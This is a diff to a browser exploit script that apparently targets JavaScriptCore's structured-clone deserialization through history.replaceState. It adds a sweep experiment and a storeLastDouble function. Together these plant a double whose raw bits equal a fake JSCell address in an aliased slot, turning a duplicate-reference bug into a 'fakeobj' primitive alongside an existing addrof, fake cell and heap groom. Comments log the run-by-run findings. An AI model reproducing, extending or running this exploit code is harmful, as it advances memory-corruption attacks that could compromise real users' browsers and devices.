@@ -241,7 +241,7 @@ const IDENT_OFFSET = 0x20;
 const LEAK_SLOT_INDEX = 2;
 const LEAK_SLOT_OFFSET = 0x10 + 8 * LEAK_SLOT_INDEX;
 
-const REVISION = "slopkit-core-14";
+const REVISION = "slopkit-core-15";
 const attemptKey = `${REVISION}:attempts`;
 
 const burstKey = `${REVISION}:burst`;
@@ -936,17 +936,28 @@ function resetAttemptState() {
 // confused slot aliased filler[32764]. Shapes where 32764 is inside the value
 // table should alias a filler element; shapes where the table is smaller than
 // 32764 should read past its end.
+// run55: the sweep showed the rule. In every coherent shape the duplicate slot
+// came back as filler[fillerLen-1] -- the last value the deserializer created.
+// So the alias target is a slot we choose, and the remaining question is
+// whether the reader copies that value or reads its raw bits. If it reads raw
+// bits, a double in that slot becomes an arbitrary JSCell pointer: fakeobj.
+//
+// Each step therefore sets a distinctive object at the last slot, then a double
+// whose bits are fakeAddress. A number coming back means the value is copied
+// faithfully; our fake cell coming back means the bits were reinterpreted.
 const SWEEP_LADDER = [
-  { fl: 0xfffd, ci: 0xffff }, // baseline: reproduces filler=32764
-  { fl: 0x7ff0, ci: 0xffff }, // filler ends just below the alias index
-  { fl: 0x400, ci: 0xffff },  // alias index lands in the root array
-  { fl: 0x100, ci: 0x400 },   // small everything
-  { fl: 0x40, ci: 0x40 },     // table far smaller than 32764
-  { fl: 0x8000, ci: 0x80 },   // filler above the index, tiny root
+  { fl: 0x7ff0, ci: 0xffff, last: "tag" },
+  { fl: 0x7ff0, ci: 0xffff, last: "dbl" },
+  { fl: 0x7ff0, ci: 0xffff, last: "dblenc" },
+  { fl: 0x400, ci: 0xffff, last: "tag" },
+  { fl: 0x400, ci: 0xffff, last: "dbl" },
+  { fl: 0x400, ci: 0xffff, last: "dblenc" },
 ];
 
 let sweepLadder = null;
 let sweepIndex = 0;
+let lastSlotMode = "obj";   // "obj" | "tag" | "dbl"
+let lastTagValue = 0;
 
 function initSweep() {
   let q = null;
@@ -955,18 +966,22 @@ function initSweep() {
   const ci = parseInt(q.get("ci"), 0);
   if (fl > 0) FILLER_LEN = fl;
   if (ci > 0) CONTROL_INDEX = ci;
+  const last = q.get("last");
+  if (last === "tag" || last === "dbl" || last === "dblenc") lastSlotMode = last;
+  if (last === "tag") lastTagValue = parseInt(q.get("tag"), 0) || 0x71;
   if (q.get("sweep") === "1") sweepLadder = SWEEP_LADDER;
 }
 
 function applySweepConfig() {
-  if (sweepLadder === null) return;
+  if (sweepLadder === null) { return; }
   const cfg = sweepLadder[sweepIndex % sweepLadder.length];
   FILLER_LEN = cfg.fl;
   CONTROL_INDEX = cfg.ci;
+  lastSlotMode = cfg.last || "obj";
   emit(
     "SSV-CONFIG",
     `step=${sweepIndex % sweepLadder.length}-fl=0x${cfg.fl.toString(16)}` +
-      `-ci=0x${cfg.ci.toString(16)}`,
+      `-ci=0x${cfg.ci.toString(16)}-last=${lastSlotMode}`,
   );
   sweepIndex++;
 }
@@ -1123,6 +1138,13 @@ function buildAndStoreGraph() {
   for (let b = 0; b < FILLER_BIGINTS && pos < FILLER_LEN; ++b)
     fillerGraph[pos++] = huge + BigInt(b);
   while (pos < FILLER_LEN) fillerGraph[pos++] = {};
+
+  // run55: the alias lands on the last slot, so the last slot is the lever.
+  // "tag" makes it an object we can recognise by its property, "dbl" leaves a
+  // placeholder that storeLastDouble() replaces once fakeAddress is known.
+  if (lastSlotMode === "tag" && FILLER_LEN > 0) {
+    fillerGraph[FILLER_LEN - 1] = { probe: 0x51 + (lastTagValue & 0xf) };
+  }
 
   outerGraph = new Array(CONTROL_INDEX + 1);
   outerGraph[0] = fillerGraph;
@@ -1334,6 +1356,51 @@ function SHORT(value) {
   return t;
 }
 
+// run55: rebuild the graph with the last filler slot holding a double whose
+// bits are `pointer`. If the deserializer reinterprets that slot's raw bits as
+// a JSValue, the confused slot becomes an object at that address -- the fake
+// cell we already prepared at host+0x10 -- and the primitive is done.
+function storeLastDouble(pointer) {
+  try {
+    // JSC stores a double in a JSValue slot *encoded*: raw bits = d + 2^49.
+    //   "dbl"    stores bits(fakeAddress)      -> raw slot = fakeAddress + 2^49
+    //   "dblenc" stores bits(fakeAddress - 2^49) -> raw slot = fakeAddress
+    // Whichever way this build reads the slot, one of the two has to line up.
+    const encoded = lastSlotMode === "dblenc";
+    const target = encoded
+      ? BigInt.asUintN(64, BigInt(pointer) - (1n << 49n))
+      : BigInt(pointer);
+    scratchWords[0] = Number(target & 0xffffffffn);
+    scratchWords[1] = Number((target >> 32n) & 0xffffffffn);
+    const bits = scratchDouble[0];
+
+    const filler = new Array(FILLER_LEN);
+    let pos = 0;
+    const huge = 1n << 40n;
+    for (let b = 0; b < FILLER_BIGINTS && pos < FILLER_LEN; ++b)
+      filler[pos++] = huge + BigInt(b);
+    while (pos < FILLER_LEN - 1) filler[pos++] = {};
+    filler[FILLER_LEN - 1] = bits;
+
+    const root = new Array(CONTROL_INDEX + 1);
+    root[0] = filler;
+    root[1] = referenceTarget;
+    root[2] = referenceTarget;
+    root[CONTROL_INDEX] = CONTROL_INT;
+
+    history.replaceState(root, "");
+    fillerGraph = filler;
+    outerGraph = root;
+    emit(
+      "SSV-STORE-LASTDBL",
+      `at=${FILLER_LEN - 1}-bits=${hex(pointer)}-mode=${lastSlotMode}` +
+        `-finite=${Number.isFinite(bits)}`,
+    );
+  } catch (error) {
+    emit("SSV-STORE-LASTDBL-FAIL", String(error?.name).slice(0, 24));
+  }
+}
+
 function loadHistoryCritical() {
   let result = null;
   let candidate = null;
@@ -1359,6 +1426,19 @@ function loadHistoryCritical() {
       typeof result[DUPLICATE_INDEX] !== "object" ||
       result[DUPLICATE_INDEX] === null
     ) {
+      // run55: a number here is the answer to the last-double experiment: the
+      // value was copied faithfully, so the slot is read as a value and not as
+      // raw bits. An object where a number was stored is the opposite.
+      try {
+        emit(
+          "SSV-SLOT-TYPE",
+          `type=${typeof result[DUPLICATE_INDEX]}` +
+            `-value=${typeof result[DUPLICATE_INDEX] === "number"
+              ? result[DUPLICATE_INDEX]
+              : "n/a"}` +
+            `-last=${lastSlotMode}-fl=0x${FILLER_LEN.toString(16)}`,
+        );
+      } catch (_) {}
       result[DUPLICATE_INDEX] = undefined;
       result = null;
       clearPredecessor();
@@ -1952,6 +2032,10 @@ function beginComposition() {
     "FAKE-ADDRESS",
     `host=${hex(hostAddress)}-fake=${hex(fakeAddress)}` + "-delta=0x10",
   );
+  // run55: the graph was stored before addrof, so it cannot contain the fake
+  // address. The last-double experiment therefore stores it a second time,
+  // now that the address is known, just before the groom.
+  if (lastSlotMode === "dbl" || lastSlotMode === "dblenc") storeLastDouble(fakeAddress);
   runGroomAndLoad();
 }
 
